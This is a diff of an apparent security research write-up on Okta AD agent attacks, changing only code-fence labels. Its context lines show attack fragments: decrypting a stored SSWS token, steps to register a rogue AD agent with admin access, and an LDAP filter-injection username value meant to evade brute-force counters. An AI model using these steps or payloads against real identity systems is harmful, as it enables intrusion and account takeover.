@@ -131,7 +131,7 @@ $k = [System.Security.Cryptography.ProtectedData]::Unprotect(
 
 With decrypted SSWS token, register rogue agent:
 
-```
+```text
 # Fake AD Agent creation with Okta admin access (no server compromise needed):
 Step 1: GET /oauth2/authorize?redirect_uri=/oauth-response&response_type=code
               &client_id=cappT0Hfy97F1BoO1UTR&prompt=select_account
@@ -261,7 +261,7 @@ sanitization. Parentheses + LDAP filter metacharacters interpreted by LDAP
 server → inject additional filter conditions. Practical impact: brute-force
 protection counter evasion.
 
-```
+```text
 # Username field in LDAP authentication request:
 username: admin)(|(objectClass=*
 ```
